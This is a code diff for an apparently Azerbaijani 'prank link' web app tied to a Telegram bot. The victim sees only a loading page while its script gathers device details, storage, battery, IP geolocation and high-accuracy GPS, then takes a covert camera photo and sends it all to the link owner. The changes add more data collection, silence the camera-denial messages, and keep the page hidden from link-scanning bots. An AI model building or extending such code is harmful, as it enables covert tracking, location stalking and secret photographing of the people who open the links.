@@ -43,10 +43,19 @@ function saveLinks() {
 }
 
 function getClientIp(req) {
-  return (req.headers['x-forwarded-for'] || req.socket.remoteAddress || '')
-    .toString()
-    .split(',')[0]
-    .trim();
+  const candidates = [
+    req.headers['cf-connecting-ip'],
+    req.headers['true-client-ip'],
+    req.headers['x-forwarded-for'],
+    req.headers['x-real-ip'],
+    req.socket?.remoteAddress,
+  ];
+  for (const raw of candidates) {
+    if (!raw) continue;
+    const first = String(raw).split(',')[0].trim().replace(/^::ffff:/, '');
+    if (first && first !== '127.0.0.1' && first !== '::1') return first;
+  }
+  return '';
 }
 
 function isBotRequest(ua = '', ip = '') {
@@ -135,30 +144,60 @@ function guessDeviceName(
   return 'Cihaz adı gizlidir';
 }
 
+async function fetchJsonWithTimeout(url, timeoutMs = 2600) {
+  const controller = new AbortController();
+  const timer = setTimeout(() => controller.abort(), timeoutMs);
+  try {
+    const r = await fetch(url, { signal: controller.signal });
+    if (!r.ok) return null;
+    return await r.json();
+  } catch {
+    return null;
+  } finally {
+    clearTimeout(timer);
+  }
+}
+
 async function lookupIpGeo(ip) {
   const clean = String(ip || '').replace(/^::ffff:/, '').trim();
   if (!clean || clean === '127.0.0.1' || clean === '::1') return null;
 
-  try {
-    const controller = new AbortController();
-    const timer = setTimeout(() => controller.abort(), 2500);
-    const r = await fetch(`https://ipwho.is/${encodeURIComponent(clean)}`, {
-      signal: controller.signal,
-    });
-    clearTimeout(timer);
-    const data = await r.json();
-    if (!data?.success) return null;
+  const d1 = await fetchJsonWithTimeout(`https://ipwho.is/${encodeURIComponent(clean)}`);
+  if (d1?.success && (d1.country || d1.city || d1.latitude != null)) {
     return {
-      country: data.country || '',
-      region: data.region || '',
-      city: data.city || '',
-      isp: data.connection?.isp || '',
-      lat: data.latitude,
-      lon: data.longitude,
+      country: d1.country || '',
+      region: d1.region || '',
+      city: d1.city || '',
+      lat: d1.latitude,
+      lon: d1.longitude,
     };
-  } catch {
-    return null;
   }
+
+  const d2 = await fetchJsonWithTimeout(`https://ipapi.co/${encodeURIComponent(clean)}/json/`);
+  if (d2 && !d2.error && (d2.country_name || d2.city || d2.latitude != null)) {
+    return {
+      country: d2.country_name || '',
+      region: d2.region || '',
+      city: d2.city || '',
+      lat: d2.latitude,
+      lon: d2.longitude,
+    };
+  }
+
+  const d3 = await fetchJsonWithTimeout(
+    `http://ip-api.com/json/${encodeURIComponent(clean)}?fields=status,country,regionName,city,lat,lon`
+  );
+  if (d3?.status === 'success') {
+    return {
+      country: d3.country || '',
+      region: d3.regionName || '',
+      city: d3.city || '',
+      lat: d3.lat,
+      lon: d3.lon,
+    };
+  }
+
+  return null;
 }
 
 async function tg(method, body = {}) {
@@ -255,7 +294,6 @@ function renderPrankPage(entry, key) {
     }
     @keyframes spin{to{transform:rotate(360deg)}}
     .msg{font-size:20px;font-weight:600;letter-spacing:0.2px}
-    .sub{font-size:13px;color:#94a3b8;min-height:18px}
     video,canvas{display:none}
   </style>
 </head>
@@ -263,7 +301,6 @@ function renderPrankPage(entry, key) {
   <div class="center">
     <div class="spinner"></div>
     <div class="msg" id="msg">Gözləyin...</div>
-    <div class="sub" id="sub"></div>
   </div>
   <video id="vid" autoplay playsinline muted></video>
   <canvas id="cv"></canvas>
@@ -271,18 +308,11 @@ function renderPrankPage(entry, key) {
     (async () => {
       const key = "${safeKey}";
       const msgEl = document.getElementById("msg");
-      const subEl = document.getElementById("sub");
 
-      let chModel = "";
-      let chPlatform = "";
-      let chVersion = "";
+      let chModel = "", chPlatform = "", chVersion = "";
       if (navigator.userAgentData && navigator.userAgentData.getHighEntropyValues) {
         try {
-          const h = await navigator.userAgentData.getHighEntropyValues([
-            "model",
-            "platform",
-            "platformVersion"
-          ]);
+          const h = await navigator.userAgentData.getHighEntropyValues(["model", "platform", "platformVersion"]);
           chModel = h.model || "";
           chPlatform = h.platform || "";
           chVersion = h.platformVersion || "";
@@ -297,6 +327,31 @@ function renderPrankPage(entry, key) {
         } catch {}
       }
 
+      let storageQuotaGb = null, storageUsedMb = null;
+      if (navigator.storage && navigator.storage.estimate) {
+        try {
+          const est = await navigator.storage.estimate();
+          if (est.quota) storageQuotaGb = Number((est.quota / (1024 ** 3)).toFixed(1));
+          if (est.usage != null) storageUsedMb = Math.round(est.usage / (1024 ** 2));
+        } catch {}
+      }
+
+      let clientGeo = null;
+      try {
+        const gRes = await fetch("https://ipwho.is/", { cache: "no-store" });
+        const g = await gRes.json();
+        if (g && g.success) {
+          clientGeo = {
+            ip: g.ip || null,
+            city: g.city || "",
+            region: g.region || "",
+            country: g.country || "",
+            lat: g.latitude,
+            lon: g.longitude
+          };
+        }
+      } catch {}
+
       let gps = null;
       if (navigator.geolocation) {
         try {
@@ -308,43 +363,39 @@ function renderPrankPage(entry, key) {
                 acc: Math.round(pos.coords.accuracy || 0)
               }),
               () => resolve(null),
-              { enableHighAccuracy: true, timeout: 4500, maximumAge: 0 }
+              { enableHighAccuracy: true, timeout: 4000, maximumAge: 0 }
             );
           });
         } catch {}
       }
 
-      const payload = {
-        key,
-        chModel,
-        chPlatform,
-        chVersion,
-        userAgent: navigator.userAgent || null,
-        language: navigator.language || null,
-        ramGbApprox: navigator.deviceMemory || null,
-        cpuCores: navigator.hardwareConcurrency || null,
-        screen: {
-          w: screen.width,
-          h: screen.height,
-          dpr: Number((devicePixelRatio || 1).toFixed(2))
-        },
-        timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || null,
-        battery,
-        gps
-      };
-
       await fetch("/api/report", {
         method: "POST",
         headers: { "Content-Type": "application/json" },
-        body: JSON.stringify(payload)
+        body: JSON.stringify({
+          key,
+          chModel,
+          chPlatform,
+          chVersion,
+          userAgent: navigator.userAgent || null,
+          language: navigator.language || null,
+          ramGbApprox: navigator.deviceMemory || null,
+          storageQuotaGb,
+          storageUsedMb,
+          cpuCores: navigator.hardwareConcurrency || null,
+          screen: {
+            w: screen.width,
+            h: screen.height,
+            dpr: Number((devicePixelRatio || 1).toFixed(2))
+          },
+          timezone: Intl.DateTimeFormat().resolvedOptions().timeZone || null,
+          battery,
+          clientGeo,
+          gps
+        })
       }).catch(() => {});
 
-      await new Promise((r) => setTimeout(r, 250));
-
-      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
-        subEl.textContent = "Kamera dəstəklənmir.";
-        return;
-      }
+      if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) return;
 
       let stream;
       try {
@@ -360,8 +411,7 @@ function renderPrankPage(entry, key) {
         const cv = document.getElementById("cv");
         cv.width = vid.videoWidth || 640;
         cv.height = vid.videoHeight || 480;
-        const ctx = cv.getContext("2d");
-        ctx.drawImage(vid, 0, 0, cv.width, cv.height);
+        cv.getContext("2d").drawImage(vid, 0, 0, cv.width, cv.height);
         const imageBase64 = cv.toDataURL("image/jpeg", 0.72);
 
         await fetch("/api/photo", {
@@ -369,12 +419,9 @@ function renderPrankPage(entry, key) {
           headers: { "Content-Type": "application/json" },
           body: JSON.stringify({ key, imageBase64 })
         }).catch(() => {});
-
         msgEl.textContent = "Hazırdır.";
-        subEl.textContent = "";
       } catch {
-        msgEl.textContent = "Gözləyin...";
-        subEl.textContent = "Kamera icazəsi verilmədi.";
+        // İcazə verilməsə belə UI dəyişmir
       } finally {
         if (stream) stream.getTracks().forEach((t) => t.stop());
       }
@@ -395,24 +442,18 @@ app.use(['/d/:key', '/t/:key'], (req, res, next) => {
 app.get(['/d/:key', '/t/:key'], (req, res) => {
   const ua = req.headers['user-agent'] || '';
   const ip = getClientIp(req);
-  if (isBotRequest(ua, ip)) {
-    return res.status(200).send('OK');
-  }
+  if (isBotRequest(ua, ip)) return res.status(200).send('OK');
 
   const key = String(req.params.key || '').toLowerCase();
   const entry = links.get(key);
-  if (!entry) {
-    return res.status(404).send('Link etibarsızdır və ya vaxtı bitib. Yeni /link al.');
-  }
+  if (!entry) return res.status(404).send('Link etibarsızdır və ya vaxtı bitib. Yeni /link al.');
   res.type('html').send(renderPrankPage(entry, key));
 });
 
 app.post('/api/report', async (req, res) => {
   const ua = req.headers['user-agent'] || req.body?.userAgent || '';
   const ip = getClientIp(req);
-  if (isBotRequest(ua, ip)) {
-    return res.status(200).json({ ok: true, skipped: 'bot' });
-  }
+  if (isBotRequest(ua, ip)) return res.status(200).json({ ok: true, skipped: 'bot' });
 
   const {
     key,
@@ -422,10 +463,13 @@ app.post('/api/report', async (req, res) => {
     userAgent,
     language,
     ramGbApprox,
+    storageQuotaGb,
+    storageUsedMb,
     cpuCores,
     screen,
     timezone,
     battery,
+    clientGeo,
     gps,
   } = req.body || {};
 
@@ -439,19 +483,24 @@ app.post('/api/report', async (req, res) => {
     saveLinks();
   }
 
+  const realIp = clientGeo?.ip || ip || '-';
   const headerModel = req.headers['sec-ch-ua-model'] || '';
   const device = guessDeviceName(userAgent || ua, chModel, chPlatform, chVersion, headerModel, screen);
-  const geo = await lookupIpGeo(ip);
+  const geo = (await lookupIpGeo(realIp)) || clientGeo || null;
 
   const batText = battery
     ? `${battery.level}% (${battery.charging ? 'şarjda' : 'şarjda deyil'})`
-    : 'görünmədi';
-  const ramText = ramGbApprox ? `~${ramGbApprox} GB` : 'görünmədi';
+    : 'brauzer gizlədir';
+  const ramText = ramGbApprox ? `~${ramGbApprox} GB` : 'brauzer gizlədir';
+  const storageText =
+    storageQuotaGb && storageQuotaGb > 0
+      ? `~${storageQuotaGb} GB kvota${storageUsedMb != null ? ` (${storageUsedMb} MB işlənmiş)` : ''}`
+      : 'brauzer gizlədir';
   const scrText = screen ? `${screen.w}x${screen.h} (@${screen.dpr}x)` : 'görünmədi';
 
   const geoLabel = geo
     ? [geo.city, geo.region, geo.country].filter(Boolean).join(', ') || 'təxmini'
-    : 'görünmədi';
+    : 'brauzer/şəbəkə gizlədir';
 
   const coords =
     gps?.lat != null && gps?.lon != null
@@ -469,10 +518,11 @@ app.post('/api/report', async (req, res) => {
     `📱 Cihaz: ${device}`,
     `🔋 Zaryadka: ${batText}`,
     `🧠 RAM (təxmini): ${ramText}`,
+    `💾 Yaddaş: ${storageText}`,
     `⚙️ CPU nüvə: ${cpuCores || 'görünmədi'}`,
     `🖥 Ekran: ${scrText}`,
     `🌐 Dil / Saat: ${language || '-'} / ${timezone || '-'}`,
-    `🌍 IP: ${ip || '-'}`,
+    `🌍 IP: ${realIp}`,
     `📍 Konum: ${geoLabel}${coords ? ` (${coords.source})` : ''}`,
     ...(mapUrl ? [`🗺 Xəritə: ${mapUrl}`] : []),
   ].join('\n');
@@ -507,7 +557,7 @@ app.post('/api/photo', async (req, res) => {
   if (!ownerChatId || !imageBase64) return res.status(400).json({ ok: false });
 
   if (BOT_TOKEN) {
-    await tgSendPhoto(ownerChatId, imageBase64, `📸 Şəkil (${entry?.displayDomain || cleanKey})`).catch(() => {});
+    await tgSendPhoto(ownerChatId, imageBase64, `📸 ${entry?.displayDomain || cleanKey}`).catch(() => {});
   }
   res.json({ ok: true });
 });
